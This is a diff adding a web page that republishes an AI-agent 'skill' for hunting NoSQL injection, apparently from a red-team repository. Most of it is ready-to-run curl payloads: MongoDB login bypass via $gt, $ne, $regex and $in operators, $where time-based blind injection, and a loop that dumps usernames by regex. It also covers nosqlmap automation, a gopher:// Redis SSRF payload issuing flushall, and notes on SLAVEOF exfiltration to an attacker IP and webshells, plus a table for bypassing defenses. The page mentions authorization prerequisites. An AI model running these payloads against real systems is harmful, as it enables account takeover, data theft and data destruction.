@@ -1,0 +1,123 @@
+<!doctype html>
+<html lang="zh-CN" data-type="software">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=5, user-scalable=yes, viewport-fit=cover">
+<meta name="description" content="Hunt NoSQL Injection — MongoDB operator injection ($where, $regex, $gt, $ne), CouchDB, Redis command injection, auth bypass via NoSQLi, data dump. Use when target uses MongoDB/Mongoose, CouchDB, Redis, or shows NoSQL err">
+<meta name="theme-color" content="#f8fafb">
+<meta name="page-type" content="software">
+<meta name="site-kind" content="software">
+<title>HUNT-NOSQLI — NoSQL Injection · 大模型技能合集</title>
+<link rel="stylesheet" href="../../assets/styles.css?v=9c14ac647d46">
+<link rel="icon" href="../../assets/favicon.png" type="image/png">
+<script defer src="../../assets/app.js?v=c4c67a4ad2ea"></script>
+</head>
+<body data-page="">
+<a class="skip" href="#main">跳到主要内容</a>
+<header class="topbar"><div class="wrap header-inner">
+<a class="brand" href="../../"><span class="logo" aria-hidden="true"><i></i></span>大模型技能合集</a>
+<nav class="site-nav" aria-label="主导航"><a href="../../">本周精选</a><a href="../../catalog/">技能库</a><a href="../../guide/">使用方法</a></nav>
+</div></header>
+<main id="main"><p id="copy-status" class="sr-only" aria-live="polite"></p>
+<div class="wrap narrow content-page">
+<a class="back" href="../../catalog/?repo=uphiago%2Frecon-skills">浏览同仓库技能</a>
+<section class="detail-head">
+<h1>HUNT-NOSQLI — NoSQL Injection</h1>
+<p class="lede">Hunt NoSQL Injection — MongoDB operator injection ($where, $regex, $gt, $ne), CouchDB, Redis command injection, auth bypass via NoSQLi, data dump. Use when target uses MongoDB/Mongoose, CouchDB, Redis, or shows NoSQL err</p>
+
+<div class="detail-actions"><button class="button button-primary" type="button" data-copy-skill-url="https://jiarus.github.io/llm-skill-room/skills/github-hunt-nosqli-bbae77f34d/" data-copy-success="已复制安装说明和技能地址，可粘贴给豆包或任意 AI。">复制给 AI</button><a class="button button-outline" download href="../../downloads/github-hunt-nosqli-bbae77f34d-fd7e2e8105e8.zip">下载技能包</a><button class="copy-link" type="button" data-copy-skill-url="https://github.com/uphiago/recon-skills/blob/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/redteam/hunt-nosqli/SKILL.md" data-copy-success="已复制安装说明和技能地址，可粘贴给豆包或任意 AI。">复制 GitHub 原文指令</button></div>
+
+</section>
+<section class="panel detail-trend"><div class="pick-chart star-chart-detail" data-star-history="uphiago/recon-skills" data-star-count="1414" data-chart-mode="detail">
+<header class="star-chart-head"><div><h2>星标增长趋势</h2><p data-period-growth>近 30 周累计新增 Star</p></div><p class="star-chart-current"><span>当前 Star</span><strong data-current-stars>1,414</strong></p></header><svg viewBox="0 0 760 300" role="img" aria-label="uphiago/recon-skills GitHub 星标增长曲线">
+<defs><linearGradient id="star-area-f171b433" x1="0" y1="0" x2="0" y2="1"><stop offset="0%" stop-color="#4d9285" stop-opacity=".22"/><stop offset="100%" stop-color="#4d9285" stop-opacity="0"/></linearGradient></defs>
+<path class="pick-chart-track" d="M78 238H742"/>
+</svg></div></section>
+<section class="panel skill-docs" aria-labelledby="skill-docs-title">
+<header><div><p class="eyebrow">原作者说明</p><h2 id="skill-docs-title">技能详细说明</h2></div><a href="https://github.com/uphiago/recon-skills/blob/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/redteam/hunt-nosqli/SKILL.md" target="_blank" rel="noopener">查看作者原文 ↗</a></header>
+<div class="skill-doc-body"><h4>When to Use</h4><ul><li>Target uses MongoDB/Mongoose, CouchDB, Redis.</li><li>Shows NoSQL error messages.</li></ul><h4>Prerequisites</h4><ul><li>Explicit authorization, target boundaries, and rate limits for the target.</li><li>Tooling: <code>curl</code>.</li><li>A writable evidence directory: <code>export OUTPUT_DIR=&quot;${OUTPUT_DIR:-./output}&quot; &amp;&amp; mkdir -p &quot;$OUTPUT_DIR&quot;</code>.</li><li>For any state-changing step (writes, uploads, credential attempts), obtain explicit confirmation immediately before the command.</li></ul><h4>How to Run</h4><pre><code class="language-bash"># Set once per engagement; every step below uses these.
+TARGET=&quot;example.com&quot;   # or the engagement target
+export OUTPUT_DIR=&quot;${OUTPUT_DIR:-./output}&quot;
+
+# Operator injection in JSON body
+curl --max-time 30 --connect-timeout 10 -s -X POST https://$TARGET/api/login \
+  -H &quot;Content-Type: application/json&quot; \
+  -d &#x27;{&quot;username&quot;: {&quot;$gt&quot;: &quot;&quot;}, &quot;password&quot;: {&quot;$gt&quot;: &quot;&quot;}}&#x27;
+
+# Regex wildcard — match any username
+curl --max-time 30 --connect-timeout 10 -s -X POST https://$TARGET/api/login \
+  -H &quot;Content-Type: application/json&quot; \
+  -d &#x27;{&quot;username&quot;: {&quot;$regex&quot;: &quot;.*&quot;}, &quot;password&quot;: {&quot;$regex&quot;: &quot;.*&quot;}}&#x27;
+
+# ne (not equal) bypass
+curl --max-time 30 --connect-timeout 10 -s -X POST https://$TARGET/api/login \
+  -H &quot;Content-Type: application/json&quot; \
+  -d &#x27;{&quot;username&quot;: &quot;admin&quot;, &quot;password&quot;: {&quot;$ne&quot;: &quot;wrong&quot;}}&#x27;</code></pre><h4>Procedure</h4><p>The phases below are the procedure. Keep each probe bounded (<code>--max-time</code>), record evidence beneath <code>OUTPUT_DIR</code>, and stop at the stop-conditions listed in Pitfalls.</p><h4>Crown Jewel Targets</h4><p>NoSQL injection is most valuable when it bypasses authentication (Critical) or leaks the entire user collection (High).</p><p><strong>Highest-value chains:</strong></p><ul><li><strong>MongoDB auth bypass</strong> — <code>{&quot;username&quot;: {&quot;$gt&quot;: &quot;&quot;}, &quot;password&quot;: {&quot;$gt&quot;: &quot;&quot;}}</code> logs in as first user in collection (usually admin)</li><li><strong>$where JS injection</strong> — if $where is enabled: blind injection → data exfil</li><li><strong>Redis command injection</strong> — via SSRF or direct TCP, SLAVEOF attacker-ip → config write → webshell</li><li><strong>Elasticsearch injection</strong> — _search endpoint with Groovy script injection (pre-5.0) → RCE</li></ul><hr><h4>Attack Surface Signals</h4><h5>URL &amp; Param Patterns</h5><pre><code>/api/users/login         POST with JSON body
+/api/search?q=
+/api/find?filter=
+/api/query?where=
+Any endpoint accepting JSON body with username/password</code></pre><h5>Stack Signals</h5><div class="markdown-table-wrap"><table><thead><tr><th scope="col" style="text-align:left">Signal</th><th scope="col" style="text-align:left">Vector</th></tr></thead><tbody><tr><td style="text-align:left">MongoDB error messages in response</td><td style="text-align:left">Operator injection</td></tr><tr><td style="text-align:left">mongoose / monk in JS bundles</td><td style="text-align:left">ODM patterns</td></tr><tr><td style="text-align:left">X-Powered-By: Express</td><td style="text-align:left">Node.js + MongoDB common stack</td></tr><tr><td style="text-align:left">CouchDB/_utils UI exposed</td><td style="text-align:left">Futon/Fauxton admin</td></tr><tr><td style="text-align:left">Redis port 6379 open (via SSRF)</td><td style="text-align:left">CONFIG SET / SLAVEOF</td></tr><tr><td style="text-align:left">Elasticsearch :9200 open</td><td style="text-align:left">Script injection</td></tr></tbody></table></div><hr><h4>Step-by-Step Hunting Methodology</h4><h5>Phase 1 — Auth Bypass (MongoDB)</h5><pre><code class="language-bash"># Operator injection in JSON body
+curl --max-time 30 --connect-timeout 10 -s -X POST https://$TARGET/api/login \
+  -H &quot;Content-Type: application/json&quot; \
+  -d &#x27;{&quot;username&quot;: {&quot;$gt&quot;: &quot;&quot;}, &quot;password&quot;: {&quot;$gt&quot;: &quot;&quot;}}&#x27;
+
+# Regex wildcard — match any username
+curl --max-time 30 --connect-timeout 10 -s -X POST https://$TARGET/api/login \
+  -H &quot;Content-Type: application/json&quot; \
+  -d &#x27;{&quot;username&quot;: {&quot;$regex&quot;: &quot;.*&quot;}, &quot;password&quot;: {&quot;$regex&quot;: &quot;.*&quot;}}&#x27;
+
+# ne (not equal) bypass
+curl --max-time 30 --connect-timeout 10 -s -X POST https://$TARGET/api/login \
+  -H &quot;Content-Type: application/json&quot; \
+  -d &#x27;{&quot;username&quot;: &quot;admin&quot;, &quot;password&quot;: {&quot;$ne&quot;: &quot;wrong&quot;}}&#x27;
+
+# in array bypass
+curl --max-time 30 --connect-timeout 10 -s -X POST https://$TARGET/api/login \
+  -H &quot;Content-Type: application/json&quot; \
+  -d &#x27;{&quot;username&quot;: {&quot;$in&quot;: [&quot;admin&quot;,&quot;administrator&quot;,&quot;root&quot;]}, &quot;password&quot;: {&quot;$ne&quot;: &quot;x&quot;}}&#x27;</code></pre><h5>Phase 2 — URL Parameter Injection</h5><pre><code class="language-bash"># Array notation (Express/PHP-style)
+curl --max-time 30 --connect-timeout 10 &quot;https://$TARGET/api/users?username[$gt]=&amp;password[$gt]=&quot;
+curl --max-time 30 --connect-timeout 10 &quot;https://$TARGET/api/search?q[$regex]=.*&amp;q[$options]=i&quot;
+
+# POST form data
+curl --max-time 30 --connect-timeout 10 &quot;https://$TARGET/api/login&quot; \
+  --data &quot;username[$gt]=&amp;password[$gt]=&quot;</code></pre><h5>Phase 3 — $where Blind Injection (time-based)</h5><pre><code class="language-bash"># Test if $where is enabled (time-based detection, 5s delay)
+curl --max-time 30 --connect-timeout 10 -s -X POST https://$TARGET/api/search \
+  -H &quot;Content-Type: application/json&quot; \
+  -d &#x27;{&quot;q&quot;: {&quot;$where&quot;: &quot;function(){var d=new Date();while(new Date()-d&lt;5000){}; return true;}&quot;}}&#x27;
+# If response takes 5+ seconds → $where injection confirmed
+
+# Blind data exfil (username starts with &#x27;a&#x27;?)
+curl --max-time 30 --connect-timeout 10 -s -X POST https://$TARGET/api/search \
+  -H &quot;Content-Type: application/json&quot; \
+  -d &#x27;{&quot;q&quot;: {&quot;$where&quot;: &quot;function(){if(this.username.match(/^a/)){sleep(3000);} return true;}&quot;}}&#x27;</code></pre><h5>Phase 4 — Data Dump via Regex</h5><pre><code class="language-bash"># Enumerate usernames character by character
+for c in a b c d e f g h i j k l m n o p q r s t u v w x y z; do
+  RESP=$(curl --max-time 30 --connect-timeout 10 -s -X POST https://$TARGET/api/users \
+    -H &quot;Content-Type: application/json&quot; \
+    -d &quot;{\&quot;username\&quot;: {\&quot;\$regex\&quot;: \&quot;^$c\&quot;}}&quot;)
+  echo &quot;$c: $(echo $RESP | wc -c)&quot;
+done</code></pre><h5>Phase 5 — Automation</h5><pre><code class="language-bash"># nosqlmap
+pip3 install nosqlmap
+nosqlmap -u &quot;https://$TARGET/api/login&quot; --attack 1
+
+# nosqlmap data extraction
+nosqlmap -u &quot;https://$TARGET/api/login&quot; --attack 2</code></pre><h5>Phase 6 — Redis via SSRF</h5><pre><code class="language-bash"># If SSRF found, probe internal Redis via gopher://
+curl --max-time 30 --connect-timeout 10 &quot;https://$TARGET/fetch?url=gopher://127.0.0.1:6379/_*1%0d%0a%248%0d%0aflushall%0d%0a&quot;
+
+# CONFIG SET webshell (if Redis has write access to web root)
+# Use SLAVEOF for OOB data exfil</code></pre><hr><h4>Bypass Table</h4><div class="markdown-table-wrap"><table><thead><tr><th scope="col" style="text-align:left">Defense</th><th scope="col" style="text-align:left">Bypass</th></tr></thead><tbody><tr><td style="text-align:left">JSON.parse rejects objects</td><td style="text-align:left">Use array: <code>password[$ne]=x</code> (URL params)</td></tr><tr><td style="text-align:left">Sanitizes <code>$</code></td><td style="text-align:left">Unicode: <code>$gt</code></td></tr><tr><td style="text-align:left">Blocks operator keys</td><td style="text-align:left">Nested objects deeper in structure</td></tr></tbody></table></div><hr><h4>Chain Table</h4><div class="markdown-table-wrap"><table><thead><tr><th scope="col" style="text-align:left">NoSQLi finding</th><th scope="col" style="text-align:left">Chain to</th><th scope="col" style="text-align:left">Impact</th></tr></thead><tbody><tr><td style="text-align:left">Auth bypass</td><td style="text-align:left">Admin panel access</td><td style="text-align:left">Full admin control</td></tr><tr><td style="text-align:left">User enum via regex</td><td style="text-align:left">Credential stuffing</td><td style="text-align:left">Mass ATO</td></tr><tr><td style="text-align:left">$where enabled</td><td style="text-align:left">Arbitrary JS in DB process</td><td style="text-align:left">Data exfil or DoS</td></tr><tr><td style="text-align:left">Redis via SSRF</td><td style="text-align:left">CONFIG SET / SLAVEOF</td><td style="text-align:left">Webshell or data exfil</td></tr></tbody></table></div><hr><h4>Validation</h4><p>✅ Auth bypass: logged in without valid credentials, received valid session token ✅ Data dump: returned users/documents you shouldn&#x27;t have access to ✅ Blind injection: confirmed via time-delay (&gt;4 seconds consistent)</p><p><strong>Severity:</strong></p><ul><li>Auth bypass as admin: Critical</li><li>User collection dump: High</li><li>Blind injection (no useful exfil): Medium</li></ul><h4>Pitfalls</h4><ul><li><strong>NoSQL injection without data exfiltration</strong> — blind NoSQLi returning true/false is harder to exploit. Need data extraction or auth bypass.</li><li><strong>$regex injection without enumeration proof</strong> — if <code>$regex</code> is injectable, demonstrate time-based or boolean-based data extraction.</li><li><strong>MongoDB $where injection</strong> — <code>$where</code> evaluates JavaScript. This is the highest-impact NoSQL injection variant.</li><li><strong>Operator injection vs value injection</strong> — injecting <code>{&quot;$gt&quot;:&quot;&quot;}</code> in a value field vs injecting operators in the query structure are different attack types.</li></ul><hr><h4>Verification</h4><ul><li>The payload must change behavior relative to a control request: auth bypass, extra documents, or a distinct error.</li><li>Operator injection counts only when the injected operator changes the result set or auth state, not on a 200 alone.</li><li>Requests, responses, UTC timestamps, and tool versions are recorded beneath <code>${OUTPUT_DIR:-./output}</code>.</li></ul><hr><h4>Related Skills</h4><ul><li><strong><code>hunt-sqli</code></strong> — Traditional SQL injection complements NoSQL; test both on the same parameter. Chain primitive: param accepts both SQL <code>&#x27; OR 1=1--</code> and NoSQL <code>{$gt:&quot;&quot;}</code> — test SQL first, then NoSQL operator injection.</li><li><strong><code>hunt-auth-bypass</code></strong> — NoSQLi login bypass (<code>{\&quot;$ne\&quot;:\&quot;\&quot;}</code>) is an auth-bypass primitive, not a data-read. Chain primitive: NoSQLi <code>$gt</code> bypass → admin panel → chain to further privilege escalation.</li><li><strong><code>hunt-ssrf</code></strong> — Redis via SSRF is the canonical NoSQL-injection-to-RCE path. Chain primitive: SSRF → <code>gopher://redis:6379/_CONFIG SET...</code> → cron write → RCE.</li><li><strong><code>hunt-rce</code></strong> — <code>$where</code> JavaScript injection in MongoDB can reach <code>child_process</code> if the DB process has JS engine access. Chain primitive: <code>$where</code> with sleep(5000) confirm → data exfil via JS <code>this.password</code> → admin hash crack.</li><li><strong><code>security-arsenal</code></strong> — Pull the NoSQL payload tree: <code>$gt</code>, <code>$ne</code>, <code>$regex</code>, <code>$nin</code>, <code>$where</code>, <code>$exists</code> operators, MongoDB auth-bypass JSON, PHP array injection <code>param[$regex]=.*</code> patterns.</li><li><strong><code>triage-validation</code></strong> — Apply the Pre-Severity Gate. A NoSQL auth bypass that only logs in as the <em>first</em> user in a collection (usually a test/admin account) is Critical; one that logs in as a <em>random</em> user may be Medium if you can&#x27;t target a specific victim.</li></ul></div>
+</section>
+<details class="panel source-panel" id="skill-source">
+<summary>技能来源</summary>
+<dl class="metadata"><dt>来源仓库</dt><dd><a href="https://github.com/uphiago/recon-skills/tree/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/redteam/hunt-nosqli">uphiago/recon-skills</a></dd>
+<dt>技能名称</dt><dd><code>hunt-nosqli</code></dd>
+<dt>源版本</dt><dd><code>fd7e2e8105e8</code></dd>
+<dt>许可</dt><dd>MIT</dd></dl>
+<details><summary>查看文件校验值</summary><code class="checksum">SHA-256 cd149242b65e6446bb5f42663cd6050ed8ca73d8d6443a43fa2cddf486efb2d6</code></details>
+</details></div></main>
+<footer class="footer"><div class="wrap footer-inner">
+<span>大模型技能合集</span>
+<div class="footer-links"><a href="../../trending/">热门榜</a><a href="https://github.com/jiarus/llm-skill-room">源码</a></div>
+</div></footer>
+
+
+</body></html>
